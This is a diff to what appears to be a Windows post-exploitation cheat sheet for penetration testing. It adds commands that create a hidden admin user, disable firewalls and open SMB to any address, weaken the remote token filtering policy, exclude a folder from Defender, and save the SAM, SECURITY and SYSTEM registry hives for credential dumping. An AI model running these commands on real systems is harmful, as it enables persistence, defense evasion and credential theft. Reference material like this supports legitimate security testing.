@@ -34,14 +34,29 @@ Get-ChildItem Env:    or set
 ### Common Commands
 ```bash
 # Create ADMIN User
-net user 0xmr hacker@123 /add
+net user 0xmr Pentest@123! /add
 net localgroup Administrator 0xmr /add
+
+# Disable Firewalls (Required Admin Powers)
+Set-NetFirewallProfile -All -Enabled False
+
+# TokenFiltering Policy Update
+reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+
+# Open any specific Port Eg..
+netsh advfirewall firewall add rule name="SMB Open" dir=in action=allow protocol=tcp localport=445 remoteip=any
+
+# Add Exclusion Path
+Add-MpPreference -ExclusionPath "C:\Path\To\Folder"
+
+# Check Deleted Users
+Get-ADObject -Filter 'IsDeleted -eq $true' -IncludeDeletedObjects -Properties * | Where-Object {$_.ObjectClass -eq "user"} | Format-List *
+# Restore Deleted User
+Restore-ADObject -Identity "object GUID"
 
 # Reset Password
  Set-ADAccountPassword <USERNAME> -NewPassword (ConvertTo-SecureString '<PASSWORD>' -AsPlainText -Force)
 
-# Disable Firewalls (Required Admin Powers)
- Set-NetFirewallProfile -All -Enabled False
 ```
 
 ## Credentials Discovery
@@ -66,6 +81,9 @@ reg query HKLM /f password /t REG_SZ /s
 reg query HKCU /f password /t REG_SZ /s
 
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+
+# Dump SAM,SYSTEM and SECURITY Files
+reg.exe save hklm\sam SAM   reg.exe save hklm\security SECURITY   reg.exe save hklm\system SYSTEM
 ```
 
 ## Process and Network Connections
